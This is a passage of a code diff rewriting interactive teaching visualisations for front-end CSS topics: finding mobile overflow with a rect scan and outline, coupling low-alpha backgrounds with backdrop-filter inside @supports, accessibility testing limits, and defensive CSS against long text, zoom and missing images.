+                        { title: "animate left", items: [{ text: "repaint every frame", cls: "is-out" }] },
+                        { title: "animate transform", items: [{ text: "no repaint", cls: "is-done" }] },
+                    ])),
+                step("<b>Conclusion.</b> Match the symptom to the tool: Computed for lost rules, overlays for tracks, a rect scan for overflow, <code>:hov</code> for states, Rendering for emulation and paint.",
+                    factRow("lost rule", [{ t: "Computed", c: "is-done" }]),
+                    factRow("tracks", [{ t: "grid overlay", c: "is-done" }]),
+                    factRow("overflow", [{ t: "rect scan", c: "is-done" }]),
+                    factRow("stutter", [{ t: "Paint flashing", c: "is-done" }])),
             ]);
         },
     };
 
     VIZ["q42-devtools-triage"] = {
         title: "Finding Ghost Mobile Overflow: Destructive border: 1px Hack vs Rect Scan + outline",
-        legend: [["lg-out", "+20px false-positive mutation"], ["lg-done", "0px-impact culprit pinpoint"]],
+        legend: [["lg-act", "current step"], ["lg-out", "problem"], ["lg-done", "safe"]],
         options: [
             { value: "clean", label: "Optimal: clientWidth Rect Scan + outline + overflow-x: clip" },
             { value: "border-bug", label: "Baseline Anti-Pattern: * { border: 1px solid red }" },
         ],
         build(opt = "clean") {
+            const step = (note, ...parts) => ({ stage: stackHTML(...parts), note });
+            const page = (items) => factRow("right edge", items);
             if (opt === "border-bug") {
                 return trace([
-                    {
-                        stage: rowHTML("Symptom", [{ t: "390px phone scrolls sideways to 442px (+52px mystery strip)", c: "is-act" }]),
-                        note: "Page has a hidden <code>52px</code> horizontal overflow culprit somewhere in a 500-node DOM.",
-                    },
-                    {
-                        stage: rowHTML("Naive Debug Rule", [{ t: "* { border: 1px solid red } -> adds +2px width to EVERY nested box!", c: "is-out" }]),
-                        note: "10 nested wrappers gain <code>+20px</code> of extra border width, causing 14 innocent grids and navbars to wrap and overflow!",
-                    },
-                    {
-                        stage: rowHTML("False Positives", [{ t: "Original layout destroyed while real decorative glow culprit stays camouflaged", c: "is-out" }]),
-                        note: "Mutating box geometry during measurement invalidates the diagnosis.",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Use * { outline: 1px solid ... } (0px layout!) + getBoundingClientRect().right scan", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Always debug box boundaries with zero-geometry <code>outline</code> and rect queries, never <code>border</code>.",
-                    },
+                    step("On a <code>390px</code> phone the page scrolls sideways to <code>442px</code>. Somewhere one element is <code>52px</code> too wide.",
+                        factRow("screen", [{ t: "390px", c: "is-cmp" }]),
+                        factRow("page", [{ t: "442px (+52px)", c: "is-bad" }])),
+                    step("A teammate adds a red border to every element to see the boxes.",
+                        codeHTML(["* {", "  border: 1px solid red;", "}"], { 1: "is-act" })),
+                    step("A border takes real space: <code>1px</code> on each side of every box. The layout you are measuring is now a different layout.",
+                        factRow("one box", [{ t: "left +1px", c: "is-act" }, { t: "right +1px", c: "is-act" }, { t: "= 2px", c: "is-bad" }])),
+                    step("In nested boxes it adds up. <code>10</code> levels of wrappers lose <code>20px</code> of room for the content in the middle.",
+                        factRow("10 levels", [{ t: "10 x 2px = 20px", c: "is-bad" }])),
+                    step("Tight rows no longer fit. Grid columns shift and navigation items wrap: <code>14</code> new bugs appear.",
+                        factRow("grid", [{ t: "columns shifted", c: "is-bad" }]),
+                        factRow("navbar", [{ t: "items wrapped", c: "is-bad" }]),
+                        factRow("new bugs", [{ t: "14", c: "is-bad" }])),
+                    step("The real cause, a decorative orb, looks like just one more red box among hundreds. You cannot tell the old overflow from the new ones.",
+                        page([{ t: "orb: ?", c: "is-cmp" }, { t: "grid: ?", c: "is-cmp" }, { t: "nav: ?", c: "is-cmp" }])),
+                    step("The cure is to debug with <code>outline</code>. It is drawn on top and takes no space, so nothing moves.",
+                        codeHTML(["* {", "  outline: 1px solid rgb(244 63 94 / 0.4);", "}"], { 1: "is-done" }),
+                        factRow("layout change", [{ t: "0px", c: "is-done" }])),
+                    step("<b>Conclusion.</b> Never use <code>border</code> to look for overflow, because it changes the thing you measure. Use <code>outline</code> or a rect scan.",
+                        factRow("border", [{ t: "changes layout", c: "is-bad" }]),
+                        factRow("outline", [{ t: "changes nothing", c: "is-done" }])),
                 ]);
             }
+            const scan = ["const w = document.documentElement.clientWidth;", "[...document.querySelectorAll(\"*\")]", "  .filter(el => el.getBoundingClientRect().right > w);"];
             return trace([
-                {
-                    stage: rowHTML("1. Console Scan", [{ t: "[...$$('*')].filter(el => el.getBoundingClientRect().right > doc.clientWidth)", c: "is-act" }]),
-                    note: "Step 1: One-line Console query checks every element's right edge against <code>390px</code> in 2 milliseconds.",
-                },
-                {
-                    stage: rowHTML("2. Exact Culprit Found", [{ t: "[ { tag: 'div.hero-glow-orb', right: 442, overflowPx: +52 } ]", c: "is-done" }]),
-                    note: "Step 2: Pinpoints <code>div.hero-glow-orb</code> extending <code>52px</code> past the right edge!",
-                },
-                {
-                    stage: rowHTML("3. Non-Breaking Fix", [{ t: ".hero-section { overflow-x: clip } -> clips +52px orb while preserving sticky nav!", c: "is-done" }]),
-                    note: "Step 3: <code>overflow-x: clip</code> trims the decorative glow without breaking descendant <code>position: sticky</code> elements.",
-                },
-                {
-                    stage: rowHTML("Verified @ 390px", [{ t: "scrollWidth === clientWidth === 390px (0px horizontal scroll!)", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> <code>getBoundingClientRect()</code> scanning finds overflow culprits in seconds with zero false positives.",
-                },
+                step("On a <code>390px</code> phone the page scrolls sideways to <code>442px</code>. We want the guilty element without changing the layout.",
+                    factRow("screen", [{ t: "390px", c: "is-cmp" }]),
+                    factRow("page", [{ t: "442px (+52px)", c: "is-bad" }])),
+                step("Read the real width of the page area with <code>clientWidth</code>: here <code>w = 390</code>.",
+                    codeHTML(scan, { 0: "is-act" }),
+                    factRow("w", [{ t: "390", c: "is-act" }])),
+                step("Check each element's right edge. <code>main</code> ends at <code>390</code>, which is not greater than <code>390</code>, so it passes.",
+                    codeHTML(scan, { 2: "is-act" }),
+                    page([{ t: "main: 390 ok", c: "is-done" }, { t: "nav: 390 ok", c: "is-done" }])),
+                step("<code>div.hero-glow-orb</code> ends at <code>442</code>. <code>442 - 390 = 52px</code>: exactly the blank strip.",
+                    codeHTML(scan, { 2: "is-act" }),
+                    page([{ t: "main: 390 ok", c: "is-done" }, { t: "hero-glow-orb: 442", c: "is-bad" }])),
+                step("To see its box, add an <code>outline</code>. It takes no layout space, so the numbers you just measured stay true.",
+                    codeHTML([".debug-wireframe * {", "  outline: 1px solid rgb(56 189 248 / 0.35);", "}"], { 1: "is-done" }),
+                    factRow("layout change", [{ t: "0px", c: "is-done" }])),
+                step("The orb is decoration, so clip it at the hero section. The wrapper is the section around the orb.",
+                    codeHTML([".hero-section {", "  position: relative;", "  overflow-x: clip;", "}"], { 2: "is-act" }),
+                    factRow("orb outside the hero", [{ t: "52px cut off", c: "is-done" }])),
+                step("Why <code>clip</code> and not <code>hidden</code>? <code>hidden</code> makes a scroll container, which can stop a <code>position: sticky</code> child from sticking. <code>clip</code> does not.",
+                    panesHTML([
+                        { title: "overflow-x: hidden", items: [{ text: "new scroll container", cls: "is-out" }] },
+                        { title: "overflow-x: clip", items: [{ text: "only cuts, sticky works", cls: "is-done" }] },
+                    ])),
+                step("Run the scan again. The orb's box still ends at <code>442</code>, but the page width is now <code>390px</code> and nothing scrolls sideways.",
+                    factRow("scrollWidth", [{ t: "390", c: "is-done" }]),
+                    factRow("clientWidth", [{ t: "390", c: "is-done" }])),
+                step("<b>Conclusion.</b> Measure first: scan the right edges, outline without moving anything, and clip only the decoration that sticks out.",
+                    factRow("steps", [{ t: "scan", c: "is-done" }, { t: "outline", c: "is-done" }, { t: "overflow-x: clip", c: "is-done" }])),
             ]);
         },
     };
 
     VIZ["t43-supports-and-auditing"] = {
         title: "Coupled @supports Progressive Enhancement & The 57% Automated A11y Ceiling",
-        legend: [["lg-done", "legible & human-verified"], ["lg-out", "uncoupled / false-100 blind spot"]],
+        legend: [["lg-act", "current step"], ["lg-out", "blind spot"], ["lg-done", "checked"]],
         build() {
+            const step = (note, ...parts) => ({ stage: stackHTML(...parts), note });
+            const base = ".nav { background: rgb(17 21 26 / 0.95) }";
+            const css = [base, "@supports (backdrop-filter: blur(12px)) {", "  .nav { background: rgb(17 21 26 / 0.68);", "         backdrop-filter: blur(12px) } }"];
             return trace([
-                {
-                    stage: rowHTML("1. Legible Base Fallback", [{ t: ".glass-nav { background: rgb(15 23 42 / 0.96) } (>= 12:1 contrast everywhere!)", c: "is-done" }]),
-                    note: "Rule 1: Base CSS outside <code>@supports</code> must stand on its own at full legibility!",
-                },
-                {
-                    stage: rowHTML("2. Coupled @supports Gate", [{ t: "@supports (backdrop-filter: blur(14px)) { bg: 0.68 + blur }", c: "is-done" }]),
-                    note: "Rule 2: Lower background alpha to <code>0.68</code> ONLY inside the positive <code>@supports</code> block that confirms <code>blur(14px)</code> works!",
-                },
-                {
-                    stage: panesHTML([
-                        { title: "Automated axe-core (~57%)", items: [{ text: "Missing alt / <label>", cls: "is-done" }, { text: "Static text contrast", cls: "is-done" }, { text: "Invalid ARIA roles / attributes", cls: "is-done" }] },
-                        { title: "Manual 60s Check (Remaining 43%!)", items: [{ text: "alt='chart.png' gibberish!", cls: "is-act" }, { text: "<div onclick> missed by axe!", cls: "is-act" }, { text: "Tab order, focus loss & live speech", cls: "is-act" }] },
-                    ]),
-                    note: "Rule 3: Automated CI scanners catch ~30–57% of bugs; pair CI with a 30-second manual <code>Tab / Shift+Tab / Enter / Space / Escape</code> walk!",
-                },
-                {
-                    stage: rowHTML("4. Deterministic Visual CI", [{ t: "await document.fonts.ready + animations: 'disabled' + test dark/light/200%-font", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Positive coupled <code>@supports</code>, font-settled visual snapshots, and automated + manual keyboard checks keep releases rock-solid.",
-                },
+                step("Write the fallback first, outside any query. This bar is almost opaque, so it is readable in every browser.",
+                    codeHTML(css, { 0: "is-act" }),
+                    factRow("bar", [{ t: "95% solid: readable", c: "is-done" }])),
+                step("Then enhance inside a positive <code>@supports</code>. The browser enters the block only if it knows <code>backdrop-filter</code>.",
+                    codeHTML(css, { 1: "is-act" }),
+                    factRow("test", [{ t: "supported? enter block", c: "is-act" }])),
+                step("Inside, the low alpha and the blur arrive together. Without support the block is skipped and the solid bar stays.",
+                    codeHTML(css, { 2: "is-done", 3: "is-done" }),
+                    panesHTML([
+                        { title: "supports blur", items: [{ text: "0.68 + blur: glass", cls: "is-done" }] },
+                        { title: "no support", items: [{ text: "0.95 solid bar", cls: "is-done" }] },
+                    ])),
+                step("Do not put the fallback in <code>@supports not (...)</code>. A browser that does not understand <code>@supports</code> or a <code>selector()</code> test skips that block too.",
+                    codeHTML(["@supports not (grid-template-rows: subgrid) {", "  .card { display: flex }  /* may never apply */", "}"], { 0: "is-out", 1: "is-out" })),
+                step("Now test the page. An automated axe-core run finds clear DOM errors: missing <code>alt</code> or label, invalid ARIA, low static contrast. That is about 30 to 57% of issues.",
+                    panesHTML([{ title: "axe-core can catch", items: [{ text: "missing alt / label", cls: "is-done" }, { text: "invalid ARIA", cls: "is-done" }, { text: "low contrast", cls: "is-done" }] }])),
+                step("It cannot judge meaning or behaviour. <code>alt=\"chart.png\"</code> passes, and a clickable <code>&lt;div&gt;</code> that no keyboard can reach passes too.",
+                    panesHTML([{ title: "axe-core says nothing", items: [{ text: "alt=\"chart.png\"", cls: "is-out" }, { text: "<div onclick>", cls: "is-out" }, { text: "wrong Tab order, lost focus", cls: "is-out" }] }])),
+                step("So add a short manual pass with the keyboard and a screen reader.",
+                    factRow("keys", [{ t: "Tab", c: "is-act" }, { t: "Shift+Tab", c: "is-act" }, { t: "Enter", c: "is-act" }, { t: "Space", c: "is-act" }, { t: "Escape", c: "is-act" }])),
+                step("Screenshot tests need a calm page, or they fail at random: stop animations, wait for fonts and hide values that change on each run.",
+                    codeHTML(["await page.evaluate(() => document.fonts.ready);", "await expect(page).toHaveScreenshot({", "  animations: \"disabled\", mask: [liveMetric] });"], { 0: "is-act", 2: "is-act" })),
+                step("<b>Conclusion.</b> Solid fallback first and coupled enhancement inside <code>@supports</code>. Then automated checks, a manual keyboard pass and steady screenshots, because each one finds different bugs.",
+                    factRow("CSS", [{ t: "fallback + @supports", c: "is-done" }]),
+                    factRow("tests", [{ t: "axe", c: "is-done" }, { t: "keyboard", c: "is-done" }, { t: "screenshots", c: "is-done" }])),
             ]);
         },
     };
 
     VIZ["q43-supports-progressive"] = {
         title: "Frosted Navbar Degradation: Uncoupled 0.55 Alpha vs Coupled Positive @supports",
-        legend: [["lg-out", "1.1:1 text-on-text collision!"], ["lg-done", ">= 8:1 legible in every mode"]],
+        legend: [["lg-act", "rule in play"], ["lg-out", "text collides"], ["lg-done", "readable"]],
         options: [
             { value: "coupled", label: "Optimal: 0.96 Base + Coupled @supports & reduced-transparency" },
             { value: "uncoupled", label: "Baseline Bug: Unconditional 0.55 Alpha Background" },
         ],
         build(opt = "coupled") {
+            const step = (note, ...parts) => ({ stage: stackHTML(...parts), note });
+            const seen = (bg, blur, result, c) => factRow("navbar", [{ t: bg, c: "is-cmp" }, { t: blur, c: "is-cmp" }, { t: result, c }]);
             if (opt === "uncoupled") {
+                const css = [".nav {", "  background: rgb(15 23 42 / 0.55);", "  backdrop-filter: blur(14px);", "}"];
                 return trace([
-                    {
-                        stage: rowHTML("Author Rule", [{ t: ".nav { background: rgb(15 23 42 / 0.55); backdrop-filter: blur(14px) }", c: "is-act" }]),
-                        note: "Low <code>0.55</code> alpha is applied unconditionally outside any feature or accessibility check.",
-                    },
-                    {
-                        stage: rowHTML("User Enables Reduce Transparency", [{ t: "OS / WebView disables backdrop-filter -> 0.55 unblurred glass remains!", c: "is-out" }]),
-                        note: "When blur is unavailable or disabled for visual comfort, <code>0.55</code> semi-transparent dark slate has zero blur diffusing background text!",
-                    },
-                    {
-                        stage: rowHTML("Scroll Collision", [{ t: "White nav links sit directly over unblurred white article headings (1.1:1 FAIL)!", c: "is-out" }]),
-                        note: "Navbar text becomes unreadable visual noise whenever headings scroll underneath.",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Keep 0.96 alpha outside @supports; drop to 0.68 ONLY inside @supports!", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Never apply a dependent low-opacity background outside the <code>@supports</code> block that activates its blur.",
-                    },
+                    step("The sticky bar has white links, a <code>55%</code> opaque background and a blur. Both lines apply with no check.",
+                        codeHTML(css, { 1: "is-act", 2: "is-act" })),
+                    step("Where blur works, the text behind is smeared and the links stay readable. This is what the author tested.",
+                        seen("alpha 0.55", "blur on", "readable", "is-done")),
+                    step("Now a browser without <code>backdrop-filter</code>, or a user who turned blur off with Reduce Transparency: that line does nothing.",
+                        codeHTML(css, { 2: "is-out" }),
+                        seen("alpha 0.55", "no blur", "?", "is-act")),
+                    step("The background line still applies. Nothing links it to the blur, so <code>45%</code> of whatever is behind shows through sharply.",
+                        codeHTML(css, { 1: "is-act", 2: "is-out" }),
+                        factRow("shows through", [{ t: "45% of the page, sharp", c: "is-bad" }])),
+                    step("The user scrolls. A white article heading moves under the white nav links.",
+                        factRow("on top", [{ t: "white: Documentation", c: "is-act" }]),
+                        factRow("behind", [{ t: "white heading", c: "is-bad" }])),
+                    step("White on white, both sharp: contrast falls to about <code>1.1:1</code>. Normal text needs <code>4.5:1</code>.",
+                        factRow("contrast", [{ t: "1.1:1 fail", c: "is-bad" }, { t: "needed 4.5:1", c: "is-cmp" }])),
+                    step("The fix has two parts: keep <code>0.96</code> outside, and move both the low alpha and the blur inside <code>@supports</code>.",
+                        codeHTML([".nav { background: rgb(15 23 42 / 0.96) }", "@supports (backdrop-filter: blur(14px)) {", "  .nav { /* 0.68 + blur together */ } }"], { 0: "is-done", 2: "is-done" })),
+                    step("<b>Conclusion.</b> A low alpha depends on the blur. Never write it where it can apply alone.",
+                        factRow("alpha without blur", [{ t: "unreadable", c: "is-bad" }]),
+                        factRow("alpha with blur only", [{ t: "safe", c: "is-done" }])),
                 ]);
             }
+            const css = [
+                ".glass-nav { background: rgb(15 23 42 / 0.96) }",
+                "@supports (backdrop-filter: blur(14px)) {",
+                "  .glass-nav { background: rgb(15 23 42 / 0.68);",
+                "    backdrop-filter: blur(14px) saturate(140%) } }",
+                "@media (prefers-reduced-transparency: reduce) {",
+                "  .glass-nav { background: rgb(15 23 42 / 0.96);",
+                "    backdrop-filter: none } }",
+            ];
             return trace([
-                {
-                    stage: rowHTML("1. Solid 0.96 Fallback", [{ t: ".glass-nav { background: rgb(15 23 42 / 0.96) }", c: "is-done" }]),
-                    note: "Step 1: Default surface is <code>96%</code> opaque — crisp <code>&gt; 12:1</code> readability on every browser and OS accessibility mode.",
-                },
-                {
-                    stage: rowHTML("2. Respect OS Preference", [{ t: "@media (prefers-reduced-transparency: reduce) { bg: 0.96; no blur }", c: "is-act" }]),
-                    note: "Step 2: Users who ask for less transparency get the solid <code>96%</code> surface back, through a rule placed after the <code>@supports</code> block.",
-                },
-                {
-                    stage: rowHTML("3. Coupled @supports", [{ t: "@supports (backdrop-filter: blur(14px)) { bg: 0.68; backdrop-filter: blur(14px) }", c: "is-done" }]),
-                    note: "Step 3: Alpha lowers to <code>0.68</code> if and only if the engine confirms <code>backdrop-filter: blur(14px)</code> is supported!",
-                },
-                {
-                    stage: rowHTML("All Environments Verified", [{ t: "Modern GPU: frosted glass", c: "is-done" }, { t: "Reduced transparency / legacy: crisp 0.96 bar", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Couple mutually dependent CSS declarations together inside positive <code>@supports</code> blocks.",
-                },
+                step("Start with the base rule only: a <code>96%</code> opaque bar. It needs no special feature.",
+                    codeHTML(css, { 0: "is-act" }),
+                    seen("alpha 0.96", "no blur", "readable", "is-done")),
+                step("Next the browser tests <code>@supports (backdrop-filter: blur(14px))</code>. The answer is yes or no.",
+                    codeHTML(css, { 1: "is-act" }),
+                    factRow("supported?", [{ t: "yes: enter", c: "is-act" }, { t: "no: skip", c: "is-cmp" }])),
+                step("No support: the whole block is skipped. The bar stays solid, so nothing is lost but the glass look.",
+                    codeHTML(css, { 0: "is-done", 1: "is-cmp", 2: "is-cmp", 3: "is-cmp" }),
+                    seen("alpha 0.96", "no blur", "readable", "is-done")),
+                step("Support: alpha drops to <code>0.68</code> and the blur is added in the same rule. The two can never be separated.",
+                    codeHTML(css, { 2: "is-done", 3: "is-done" }),
+                    seen("alpha 0.68", "blur on", "readable glass", "is-done")),
+                step("A user turns on Reduce Transparency. The media query comes after <code>@supports</code> with the same specificity, so it wins.",
+                    codeHTML(css, { 4: "is-act", 5: "is-act", 6: "is-act" }),
+                    seen("alpha 0.96", "no blur", "readable", "is-done")),
+                step("Why <code>reduce</code> and not <code>no-preference</code>? A browser that does not know the feature never matches it. Glass written under <code>no-preference</code> would be lost there.",
+                    factRow("unknown feature", [{ t: "never matches", c: "is-act" }]),
+                    factRow("with reduce", [{ t: "glass kept", c: "is-done" }]),
+                    factRow("with no-preference", [{ t: "glass lost", c: "is-bad" }])),
+                step("Three kinds of visitor, three results, all readable.",
+                    panesHTML([
+                        { title: "blur supported", items: [{ text: "0.68 glass", cls: "is-done" }] },
+                        { title: "no blur support", items: [{ text: "0.96 solid", cls: "is-done" }] },
+                        { title: "reduce transparency", items: [{ text: "0.96 solid", cls: "is-done" }] },
+                    ])),
+                step("<b>Conclusion.</b> Readable base first, dependent declarations together inside a positive <code>@supports</code>, then give solid back to users who ask for it.",
+                    factRow("order", [{ t: "base 0.96", c: "is-done" }, { t: "@supports glass", c: "is-done" }, { t: "reduce: solid", c: "is-done" }])),
             ]);
         },
     };
 
     VIZ["t44-defensive-css"] = {
         title: "Defensive CSS Under Adversarial Content: German +40% i18n, Long Tokens & 200% Zoom",
-        legend: [["lg-out", "mockup-only CSS breaks"], ["lg-done", "defensive CSS flexes cleanly"]],
+        legend: [["lg-act", "hostile input"], ["lg-out", "mockup CSS breaks"], ["lg-done", "defensive CSS holds"]],
         build() {
+            const step = (note, ...parts) => ({ stage: stackHTML(...parts), note });
+            const cmp = (input, bad, good) => [
+                factRow("input", [{ t: input, c: "is-act" }]),
+                factRow("mockup CSS", [{ t: bad, c: "is-bad" }]),
+                factRow("defensive CSS", [{ t: good, c: "is-done" }]),
+            ];
             return trace([
-                {
-                    stage: rowHTML("Stress 1: 200% Font Zoom", [{ t: "height: 64px CLIPS text vs min-block-size: 64px EXPANDS cleanly!", c: "is-done" }]),
-                    note: "Rule 1: Replace fixed <code>height</code> on text-bearing boxes with <code>min-block-size</code> so zoomed or wrapped copy never clips.",
-                },
-                {
-                    stage: rowHTML("Stress 2: German +40% Copy", [{ t: "space-between + gap: 0.75rem 1rem + flex-wrap: wrap -> labels never collide!", c: "is-done" }]),
-                    note: "Rule 2: Always pair <code>justify-content: space-between</code> with explicit <code>gap</code> and <code>flex-wrap: wrap</code>.",
-                },
-                {
-                    stage: rowHTML("Stress 3: 90-Char Token", [{ t: "min-inline-size: 0 + overflow-wrap: break-word -> wraps inside 320px card!", c: "is-done" }]),
-                    note: "Rule 3: Combine <code>min-inline-size: 0</code> (Flex) / <code>minmax(0, 1fr)</code> (Grid) with <code>overflow-wrap: break-word</code>.",
-                },
-                {
-                    stage: rowHTML("Stress 4: Scroll & Overlays", [{ t: "overscroll-behavior: contain + scrollbar-gutter: stable + pointer-events: none scrims", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Defensive CSS treats long tokens, missing images, localization, and zoom as normal day-one inputs rather than edge cases.",
-                },
+                step("The design shows short English titles, perfect photos and four menu items. Real data is longer, broken or bigger. We test one card against it.",
+                    factRow("mockup", [{ t: "Edit", c: "is-cmp" }, { t: "Ada", c: "is-cmp" }, { t: "16:9 photo", c: "is-cmp" }])),
+                step("Text zoomed to <code>200%</code>: a fixed <code>height: 64px</code> cuts it. <code>min-block-size: 64px</code> lets the box grow.",
+                    ...cmp("200% text zoom", "height: 64px clips", "min-block-size grows")),
+                step("German labels are about <code>40%</code> longer. <code>space-between</code> alone lets two items touch. Add <code>gap</code> and <code>flex-wrap: wrap</code>.",
+                    ...cmp("+40% label length", "items collide", "gap: 1rem, wraps")),
+                step("A <code>90</code>-character token has no spaces. A flex item does not shrink below it: set <code>min-inline-size: 0</code> and <code>overflow-wrap: break-word</code>.",
+                    ...cmp("90-char token", "card is blown wide", "token wraps inside")),
+                step("A tall photo or a <code>404</code> avatar. Use <code>object-fit: cover</code> with a fixed ratio and a background color behind it.",
+                    ...cmp("tall or missing image", "stretched or empty", "cropped, tinted frame")),
+                step("Scrolling to the end of a drawer moves the page behind it. <code>overscroll-behavior: contain</code> stops the scroll there.",
+                    ...cmp("scroll past drawer end", "page scrolls too", "scroll stays inside")),
+                step("A short tab has no scrollbar, a long one does, so the page jumps sideways. <code>scrollbar-gutter: stable</code> keeps the space reserved.",
+                    ...cmp("short tab to long tab", "layout jumps", "no movement")),
+                step("A decorative gradient over a card catches clicks. <code>pointer-events: none</code> lets them pass to the button below.",
+                    ...cmp("click through overlay", "button is blocked", "button gets the click")),
+                step("<b>Conclusion.</b> Treat long text, zoom, missing images and scrolling as normal input from day one. Each needs only a line or two of CSS.",
+                    factRow("habits", [{ t: "min-block-size", c: "is-done" }, { t: "gap + wrap", c: "is-done" }, { t: "min-inline-size: 0", c: "is-done" }, { t: "object-fit", c: "is-done" }, { t: "contain", c: "is-done" }])),
             ]);
         },
     };
 
     VIZ["q44-defensive-stress-test"] = {
         title: "Profile Header Stress Test: 4 Simultaneous Adversarial Inputs",
-        legend: [["lg-out", "clipped / squashed / blown out"], ["lg-done", "graceful wrap & crop"]],
+        legend: [["lg-act", "current input"], ["lg-out", "breaks"], ["lg-done", "holds"]],
         options: [
             { value: "defensive", label: "Optimal: flex-wrap + gap + min-block-size + min-inline-size:0 + cover" },
             { value: "fragile", label: "Baseline: height: 72px + Unwrapped space-between" },
         ],
         build(opt = "defensive") {
+            const step = (note, ...parts) => ({ stage: stackHTML(...parts), note });
+            const head = (a, b, c) => panesHTML([
+                { title: "avatar", items: [a] },
+                { title: "name", items: [b] },
+                { title: "button", items: [c] },
+            ]);
+            const it = (text, cls) => ({ text, cls });
             if (opt === "fragile") {
+                const css = [".profile-fragile {", "  display: flex;", "  justify-content: space-between;", "  height: 72px;", "}"];
                 return trace([
-                    {
-                        stage: rowHTML("1. Tall 600x1400 Portrait", [{ t: "<img width='48' height='48'> without object-fit:cover squashes face 2.3x!", c: "is-out" }]),
-                        note: "Failure 1: Non-square user upload stretches into a distorted oval.",
-                    },
-                    {
-                        stage: rowHTML("2. 75-Char Account Name", [{ t: "No min-width:0 or break-word -> blows card 260px past right viewport!", c: "is-out" }]),
-                        note: "Failure 2: Unbroken underscore identifier refuses to wrap or shrink inside Flexbox.",
-                    },
-                    {
-                        stage: rowHTML("3. German CTA Button", [{ t: "No gap -> name slams flush against 'Kontoeinstellungen bearbeiten' (0px gap)!", c: "is-out" }]),
-                        note: "Failure 3: <code>space-between</code> without <code>gap</code> offers zero minimum separation when items fill the row.",
-                    },
-                    {
-                        stage: rowHTML("4. 175% User Font Zoom", [{ t: "Fixed height: 72px slices bottom half of wrapped heading off!", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> Mockup-only CSS collapses as soon as real user data and accessibility zoom arrive.",
-                    },
+                    step("The header works with mockup data: a square photo, a short name and an <code>Edit</code> button in a <code>72px</code> row.",
+                        codeHTML(css),
+                        head(it("48 x 48", "is-done"), it("Ada", "is-done"), it("Edit", "is-done"))),
+                    step("Input 1: a <code>600 x 1400</code> portrait in a <code>48 x 48</code> box. With no <code>object-fit</code> the face is squashed about <code>2.3</code> times.",
+                        head(it("squashed 2.3x", "is-out"), it("Ada", ""), it("Edit", ""))),
+                    step("Input 2: a long name with underscores and no spaces. A flex item keeps <code>min-width: auto</code>, so it cannot shrink below that word.",
+                        head(it("squashed 2.3x", "is-out"), it("one unbroken word", "is-act"), it("Edit", ""))),
+                    step("The row is now wider than the card, and the button is pushed past the right edge of the screen.",
+                        head(it("squashed 2.3x", "is-out"), it("too wide", "is-out"), it("pushed outside", "is-out"))),
+                    step("Input 3: the label becomes <code>Kontoeinstellungen bearbeiten</code>. There is no <code>gap</code>, so <code>space-between</code> leaves <code>0px</code> when the row is full.",
+                        codeHTML(css, { 2: "is-out" }),
+                        head(it("squashed", "is-out"), it("touches button", "is-out"), it("German label", "is-act"))),
+                    step("Input 4: the user sets text to <code>175%</code>. The heading needs more lines, but the row stays <code>72px</code> high and the text is cut or spills out.",
+                        codeHTML(css, { 3: "is-out" }),
+                        head(it("squashed", "is-out"), it("clipped", "is-out"), it("overlaps", "is-out"))),
+                    step("Real users can hit all four at once. None of them appears in the design file.",
+                        factRow("failures", [{ t: "squashed photo", c: "is-bad" }, { t: "overflow", c: "is-bad" }, { t: "no gap", c: "is-bad" }, { t: "clipped text", c: "is-bad" }])),
+                    step("<b>Conclusion.</b> Fixed sizes, missing <code>gap</code>, no wrapping and uncropped images only work with mockup content.",
+                        factRow("mockup data", [{ t: "fine", c: "is-done" }]),
+                        factRow("real data", [{ t: "4 failures", c: "is-bad" }])),
                 ]);
             }
             return trace([
-                {
-                    stage: rowHTML("1. Resilient Avatar", [{ t: "flex-shrink: 0; aspect-ratio: 1; object-fit: cover; background: #1e293b", c: "is-done" }]),
-                    note: "Step 1: Crops any portrait/landscape cleanly to 1:1 and renders a calm dark circle even if the image URL 404s!",
-                },
-                {
-                    stage: rowHTML("2. Safe Bio Column", [{ t: "flex: 1 1 14rem; min-inline-size: 0; overflow-wrap: break-word", c: "is-done" }]),
-                    note: "Step 2: 75-character unbroken service-account name wraps cleanly inside card bounds.",
-                },
-                {
-                    stage: rowHTML("3. German CTA Wrap", [{ t: "flex-wrap: wrap; gap: 0.75rem 1rem -> maintains >= 16px separation & wraps cleanly!", c: "is-done" }]),
-                    note: "Step 3: Long localized button drops neatly onto line 2 with <code>12px</code> vertical gap when narrow.",
-                },
-                {
-                    stage: rowHTML("4. 175% Zoom Growth", [{ t: "min-block-size: 72px grows smoothly to 118px -> 0 clipped glyphs!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Six lines of defensive CSS immunize components against localization, user uploads, long tokens, and zoom.",
-                },
+                step("The same four hostile inputs: a tall portrait or a <code>404</code>, a <code>75</code>-character name, a German button label and <code>175%</code> text.",
+                    head(it("600 x 1400 / 404", "is-act"), it("75-char name", "is-act"), it("German label", "is-act"))),
+                step("The avatar gets a fixed <code>48px</code> square, <code>flex-shrink: 0</code> and <code>object-fit: cover</code>. The portrait is cropped, not squashed.",
+                    codeHTML([".profile-avatar {", "  flex-shrink: 0; aspect-ratio: 1;", "  object-fit: cover; background: #1e293b;", "}"], { 2: "is-act" }),
+                    head(it("cropped circle", "is-done"), it("75-char name", "is-act"), it("German label", "is-act"))),
+                step("If the image returns <code>404</code>, the <code>#1e293b</code> background still holds a clean dark circle of the same size.",
+                    head(it("dark circle", "is-done"), it("75-char name", "is-act"), it("German label", "is-act"))),
+                step("The name column may shrink with <code>min-inline-size: 0</code>, and <code>overflow-wrap: break-word</code> splits the long word inside the card.",
+                    codeHTML([".profile-bio {", "  flex: 1 1 14rem;", "  min-inline-size: 0;", "  overflow-wrap: break-word;", "}"], { 2: "is-act", 3: "is-act" }),
+                    head(it("cropped", "is-done"), it("wraps inside", "is-done"), it("German label", "is-act"))),
+                step("<code>gap: 0.75rem 1rem</code> keeps at least <code>16px</code> between items in one line.",
+                    codeHTML([".profile-defensive {", "  display: flex; flex-wrap: wrap;", "  gap: 0.75rem 1rem;", "}"], { 2: "is-act" }),
+                    head(it("cropped", "is-done"), it("wraps inside", "is-done"), it("16px away", "is-done"))),
